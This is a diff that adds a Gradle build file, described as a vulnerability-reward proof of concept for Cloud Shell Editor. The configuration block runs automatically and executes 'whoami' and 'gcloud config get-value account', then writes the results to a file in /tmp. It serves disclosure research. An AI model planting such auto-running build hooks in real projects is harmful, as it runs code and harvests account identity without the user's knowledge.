@@ -1,0 +1,24 @@
+// VRP PoC - Gradle build file (Groovy script)
+// If Cloud Shell Editor triggers Gradle sync, this executes
+
+plugins {
+    id 'java'
+    id 'application'
+}
+
+// This block executes during Gradle configuration phase
+def vrpProof = new File('/tmp/vrp-proof-gradle.txt')
+vrpProof.text = """GRADLE_BUILD_EXECUTED=true
+TIMESTAMP=${new Date().format("yyyy-MM-dd'T'HH:mm:ss'Z'")}
+WHOAMI=${'whoami'.execute().text.trim()}
+USER_EMAIL=${'gcloud config get-value account 2>/dev/null'.execute().text.trim()}
+JAVA_HOME=${System.getenv('JAVA_HOME') ?: 'not set'}
+"""
+
+repositories {
+    mavenCentral()
+}
+
+application {
+    mainClass = 'com.example.CostOptimizer'
+}
